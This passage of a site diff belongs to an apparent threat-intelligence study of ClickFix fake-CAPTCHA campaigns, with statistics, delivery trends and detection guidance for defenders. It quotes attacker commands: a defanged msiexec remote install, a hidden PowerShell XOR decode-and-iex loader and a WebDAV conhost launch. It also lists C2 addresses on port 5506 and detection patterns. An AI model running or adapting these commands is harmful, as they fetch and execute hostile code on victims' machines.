+<p>The <code>shift-art[.]com</code> campaign drove the surge: 651 domains using fake Cloudflare verification paths. The URL structure alone is worth a detection:</p>
+
+<pre class="logic-block rounded-lg p-4 overflow-x-auto text-[.8rem]"><code>msiexec /i hxxps[://]shift-art[.]com/123/cloudflare/verify/humanverfification/cloudflarechallenge/CustomerID37832738/</code></pre>
+
+<div class="cg-callout cg-callout--alert">
+  <strong>Inspect the launch and the fetch separately.</strong> On the reported MSIExec route, investigate the initiating user session, the installer process and the package source. Use process lineage when present. A package fetch alone leaves installer execution and later effects unresolved. Oct 18% → <strong>Nov 87%</strong> → Dec 34% → Jan 24% → Feb 29% → Mar 2% → Apr 14% → 1% or less May through July (0% in July).
+</div>
+
+<h3>WScript/VBS: A Failed Diversification (Dec 2025 – Feb 2026)</h3>
+<p>VBS appeared in the same collection window. It accounted for 21.9% in December 2025 and 46.3% in January, with zero in March. An archived example used <code>CreateObject("WinHttp.WinHttpRequest.5.1")</code> to fetch payloads via WScript. Its share in this archive declined while WebClient and Curl continued to appear. The cause and the effect of EDR coverage are unverified.</p>
+  </div>
+</details>
+      <h3 id="inline">Commands with no embedded URL</h3>
+      <details class="study-disclosure" data-preview-omit="archive">
+  <summary>Inline text, remote retrieval and separate runtime evidence</summary>
+  <div class="study-disclosure-body">
+<p>Here's the finding that changes the detection calculus: <strong>92% of May 2026 domains have no URL in the clipboard command at all.</strong> Up from 28% in August. The archive records the submitted text. An inline route can evaluate input without fetching a separate payload. The absence of a URL in that text leaves later network activity unresolved.</p>
+
+<p>Base64 accounted for 67% of May domains (354/528), and was near zero in the June snapshot while <strong>hex XOR</strong> (<code>$k/$d</code> variable patterns with <code>-bxor</code> decoding, 65 instances in March) held around 16% before fading to zero by July. A newer <strong>WebDAV delivery</strong> variant also appears, using <code>conhost --headless cmd /c "pushd \\IP@port\DavWWWRoot &amp;&amp; start GoogleUpdate"</code>. An archive entry shows the share reference. Host and network records could test whether anything reached it. A separate archived example shows CAPTCHA comments reinforcing the lure:</p>
+
+<pre class="logic-block rounded-lg p-4 overflow-x-auto text-[.8rem]"><code>powershell -w hidden &lt;# I am not a robot - Cloudflare ID: 8e3f2a #&gt; $k='xK9mP2';$d='4a5b6c...';
+$b=[byte[]]@();for($i=0;$i-lt$d.Length;$i+=2){$b+=[byte]("0x"+$d.Substring($i,2))-bxor[byte]$k[$i%$k.Length]};
+iex([Text.Encoding]::UTF8.GetString($b))</code></pre>
+
+<div class="cg-callout cg-callout--alert">
+  <strong>92% of May 2026 domains had no URL in the clipboard command.</strong> That share describes archive content. For inline execution, consider a separate decode-and-execute signal: unusual parent → PowerShell with <code>-enc</code>, <code>-bxor</code> operations, or <code>[Convert]::FromBase64String</code> piped to <code>iex</code>. Evaluate both candidates against their scoped routes. The WebDAV report also motivates separate correlation of process and UNC path evidence.
+</div>
+
+<p>In the classified archive, the no-URL share peaked at {{ may.no_url_pct }}% in May, then declined in June and partial July. June recorded {{ june.no_url }} of {{ june.n }} ({{ june.no_url_pct }}%). Partial July recorded {{ july.no_url }} of {{ july.n }} ({{ july.no_url_pct }}%). The <a href="#evasion">historical values table</a> has the complete sequence.</p>
+
+<h3>Port 5506 C2 Infrastructure Cluster</h3>
+<p>333 domains call back to port 5506 across 14 IPs in a few /24 ranges. One operator, one port, zero legitimate services using 5506. This is the kind of infrastructure fingerprint that makes network detection easy.</p>
+
+<div class="cg-callout cg-callout--info">
+  <strong>Any outbound connection to port 5506 from a workstation is suspicious.</strong> Port 5506 is not used by any common legitimate service. Top nodes: <code>198[.]13[.]158[.]127:5506</code> (186 domains), <code>178[.]17[.]59[.]40:5506</code> (64), <code>78[.]40[.]209[.]164:5506</code> (40).
+</div>
+  </div>
+</details>
+    </section>
+
+    <section class="study-chapter" id="reported-cases" aria-labelledby="reported-title">
+      <h2 id="reported-title">What the endpoint reports establish</h2>
+      <p class="study-lead" data-research-question="downstream">ROMULUS is a reported installer and loader route. ErrTraffic illustrates a separate signed-host module load and a later reported injection target. Use the reports to decide what each kind of event can establish.</p>
+      {% include trend-case-comparison.html %}
+      {% include trend-investigation.html study="clickfix" part="workbench" %}
+    </section>
+
+    <section class="study-chapter trend-route-framework" aria-labelledby="framework">
+      <h2 id="framework">Windows boundaries that carry across routes</h2>
+      <p class="study-lead" data-research-question="boundaries">On the catalog’s modeled Windows routes, the command interpreter must evaluate the submitted input. Starting a new interpreter and submitting input to one that is already running can produce different process evidence.</p>
+      <p class="study-prose">An installer action or a loaded DLL describes a later boundary. Confirm the specific process and operation before inferring the effect. A recorded module mapping leaves DLL entry-point execution, the cause of a downstream effect, and the separate injection relationship open.</p>
+      <details class="study-disclosure">
+  <summary>Platform routes and observation points</summary>
+  <div class="study-disclosure-body">
+<p>The Windows route modeled here begins when a user submits attacker-supplied input. The launch surface can start an interpreter with that input, or an open terminal can pass it to the existing interpreter. To reach the modeled objective, the interpreter must evaluate the input in that session. The cards show observation points reported across different cases.</p>
+<div class="cg-chain" role="list" aria-label="ClickFix observation points">
+  <div class="cg-chain-stage cg-chain-stage--blind" role="listitem">
+    <span class="cg-chain-label">Lure exposure</span>
+    <span class="cg-chain-sub">Fake CAPTCHA / reCAPTCHA page</span>
+    <span class="cg-tier-badge cg-tier-blind">LURE DELIVERY</span>
+  </div>
+  <div class="cg-chain-stage cg-chain-stage--blind" role="listitem">
+    <span class="cg-chain-label">JS → clipboard</span>
+    <span class="cg-chain-sub">Clipboard content on some lure paths</span>
+    <span class="cg-tier-badge cg-tier-blind">CLIPBOARD WRITE</span>
+  </div>
+  <div class="cg-chain-stage cg-chain-stage--t1" role="listitem">
+    <span class="cg-chain-label">Process spawn</span>
+    <span class="cg-chain-sub">New interpreter route</span>
+    <span class="cg-tier-badge cg-tier-t1">PROCESS START</span>
+  </div>
+  <div class="cg-chain-stage cg-chain-stage--t1" role="listitem">
+    <span class="cg-chain-label">Network fetch</span>
+    <span class="cg-chain-sub">IWR / IRM / WebClient / Curl</span>
+    <span class="cg-tier-badge cg-tier-t1">T1105 INGRESS TOOL</span>
+  </div>
+  <div class="cg-chain-stage cg-chain-stage--t2" role="listitem">
+    <span class="cg-chain-label">Payload write</span>
+    <span class="cg-chain-sub">File-backed delivery routes</span>
+    <span class="cg-tier-badge cg-tier-t2">FILE TELEMETRY</span>
+  </div>
+  <div class="cg-chain-stage cg-chain-stage--t3" role="listitem">
+    <span class="cg-chain-label">Cleanup</span>
+    <span class="cg-chain-sub">File deletion on some execution paths</span>
+    <span class="cg-tier-badge cg-tier-t3">T1070 CLEANUP</span>
+  </div>
+</div>
+<p>A lure visit or clipboard write provides delivery context. Look for a process start on the new-interpreter route and attributed input or runtime activity on the existing-interpreter route. Inline payloads can skip the fetch, and file writes or cleanup depend on what runs later. Fetch and file records can corroborate those steps. To tie evaluation back to a lure, correlate the user session, input and interpreter activity. See the <a href="{{ '/chokepoints/clickfix-techniques/' | relative_url }}">ClickFix Techniques chokepoint page</a> for the scoped routes and telemetry.</p>
+  </div>
+</details>
+    </section>
+
+    <section class="study-chapter" id="defensive-strategy" aria-labelledby="strategy-title">
+      <h2 id="strategy-title">Defensive strategy</h2>
+      <p class="study-lead" data-research-question="actions">Start with the user session and the runtime that received the input. Collect the adjacent events needed to establish what happened next.</p>
+      <ol class="study-prose" data-research-question="telemetry">
+        <li><strong>Investigate the handoff.</strong> Pair browser or proxy context with session-scoped launch or attributed interpreter input. A browser visit can locate exposure, while endpoint events are needed to confirm the handoff.</li>
+        <li><strong>Confirm the platform operation.</strong> Use installer, script and file activity for the ROMULUS route. For the ErrTraffic mapping boundary, require the loaded module and process identity. Investigate injection with independent target-process evidence.</li>
+        <li><strong>Reduce the opportunity.</strong> Use approved software paths and application controls appropriate to the environment. Test their effect separately from the detector’s behavior.</li>
+      </ol>
+      {% include trend-investigation.html study="clickfix" part="artifacts" guidance="recommendations" %}
+      <h3 id="recommendations">Practitioner detection references</h3>
+      <p class="study-caveat">The archived examples describe candidate selectors and correlation. The placement inventory identifies reviewed catalog bindings. Validate behavior and coverage using representative local telemetry.</p>
+      <details class="study-disclosure" data-preview-omit="archive">
+  <summary>Open technical examples, candidate logic and rule references</summary>
+  <div class="study-disclosure-body">
 <p>These are candidate selectors tied to specific behaviors. Evaluate broader process and network correlation separately from method-specific patterns. Confirm telemetry fields, environmental baselines and coverage on representative endpoint records.</p>
 
 <div class="det-rec">
@@ -666,7 +652,7 @@ level: high</code></pre>
     <span class="det-rec-tier tier-2">T1070</span>
     <div>
       <div class="det-rec-title">File write → execute → delete correlation (new Dec 2025)</div>
-      <div class="det-rec-desc">Self-delete appeared at scale in December 2025. Correlate: script written to <code>%TEMP%</code> → process execution from that path → file deletion within seconds. If artifact-based rules are your only coverage, they're now blind after execution completes. Use process execution telemetry, not file presence.</div>
+      <div class="det-rec-desc">Self-delete appeared at scale in December 2025. Correlate: script written to <code>%TEMP%</code> → process execution from that path → file deletion within seconds. After deletion, a disk check can miss the file. Historical file and process telemetry can establish the sequence when available.</div>
     </div>
   </div>
   {% if site.data.clickgrab_trends.payload_examples.self_delete.size > 0 %}
@@ -845,16 +831,60 @@ level: high
 # Run alongside the cradle-agnostic network fetch rule. Both are needed.</code></pre>
   </details>
 </div>
+  </div>
+</details>
+    </section>
 
-</div><!-- /.cg-page / .trends-content -->
-</div><!-- /.trends-layout -->
+    <section class="study-chapter" id="evidence-sources" aria-labelledby="sources-title">
+      <h2 id="sources-title">Evidence and sources</h2>
+      <p class="study-lead" data-research-question="unknowns">The archive does not establish executed payloads or affected-user counts. The ROMULUS report leaves theft of specific records unestablished. Archive statistics and candidate rules establish no measured production detector performance.</p>
+      <ul class="study-prose">
+        <li><a href="https://clickfix.carsonww.com/">ClickFix Hunter</a> supplies the classified per-domain command export used for the charts. August 2025 to July 2026, with partial July collection.</li>
+        <li><a href="https://github.com/mhaggis/ClickGrab">ClickGrab</a> supplies crawl volume and staging observations across {{ archive.meta.date_range | escape }}. The archive identifies {{ archive.meta.total_reports }} nightly reports.</li>
+        <li><a href="#case-comparison">The source-linked case comparison</a> provides the eSentire publication and incident windows. The ErrTraffic observation window is unavailable in this projection.</li>
+      </ul>
+      <details class="study-disclosure">
+  <summary>Archive totals and export date</summary>
+  <div class="study-disclosure-body">
+<p>Prepared {{ archive.meta.generated | escape }}. Crawl and classified domain totals refer to different populations.</p>
+<div class="cg-stats">
+  <div class="cg-stat">
+    <div class="cg-stat-val">{{ site.data.clickgrab_trends.meta.total_domains }}</div>
+    <div class="cg-stat-lbl">Classified ClickFix domains</div>
+  </div>
+  <div class="cg-stat">
+    <div class="cg-stat-val">{{ site.data.clickgrab_trends.meta.total_sites_crawled | divided_by: 1000 }}k+</div>
+    <div class="cg-stat-lbl">Sites crawled (ClickGrab)</div>
+  </div>
+  <div class="cg-stat">
+    <div class="cg-stat-val">{{ site.data.clickgrab_trends.domain_cradles_total.msiexec }}</div>
+    <div class="cg-stat-lbl">MSIExec deliveries</div>
+  </div>
+  <div class="cg-stat">
+    <div class="cg-stat-val">{{ site.data.clickgrab_trends.domain_evasion_totals.no_url }}</div>
+    <div class="cg-stat-lbl">Commands with no URL</div>
+  </div>
+  <div class="cg-stat">
+    <div class="cg-stat-val">{{ site.data.clickgrab_trends.domain_evasion_totals.base64 }}</div>
+    <div class="cg-stat-lbl">Base64 encoded</div>
+  </div>
+  <div class="cg-stat">
+    <div class="cg-stat-val">{{ site.data.clickgrab_trends.domain_evasion_totals.hex_xor }}</div>
+    <div class="cg-stat-lbl">Hex-XOR payloads</div>
+  </div>
+</div>
+  </div>
+</details>
+    </section>
+  </article>
+</div>
 
 <!-- ── Data injection + chart init ──────────────────────────────────── -->
 <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/highlight.js/11.10.0/styles/atom-one-dark.min.css">
 <script src="https://cdnjs.cloudflare.com/ajax/libs/highlight.js/11.10.0/highlight.min.js"></script>
 <script src="https://cdnjs.cloudflare.com/ajax/libs/highlight.js/11.10.0/languages/powershell.min.js"></script>
 <script>
-window.CLICKGRAB_TRENDS = {{ site.data.clickgrab_trends | jsonify }};
+window.CLICKGRAB_TRENDS = {domain_monthly: {{ monthly | jsonify }}};
 </script>
 <script src="{{ '/assets/js/clickgrab-trends.js' | relative_url }}"></script>
 <script>
@@ -880,28 +910,6 @@ document.querySelectorAll('.cg-infra-toggle').forEach(function(btn) {
     if (row) row.classList.toggle('expanded', !expanded);
   });
 });
-
-// Trends sidebar scroll spy
-(function() {
-  var navLinks = document.querySelectorAll('.trends-sidebar a');
-  if (!navLinks.length) return;
-  var sectionIds = [];
-  navLinks.forEach(function(link) {
-    sectionIds.push(link.getAttribute('href').slice(1));
-  });
-  var sections = sectionIds.map(function(id) { return document.getElementById(id); }).filter(Boolean);
-  if (!sections.length) return;
-  var observer = new IntersectionObserver(function(entries) {
-    entries.forEach(function(entry) {
-      if (entry.isIntersecting) {
-        navLinks.forEach(function(link) {
-          link.classList.toggle('active', link.getAttribute('href') === '#' + entry.target.id);
-        });
-      }
-    });
-  }, { rootMargin: '-20% 0px -70% 0px' });
-  sections.forEach(function(section) { observer.observe(section); });
-})();
 
 // Syntax highlighting
 (function() {
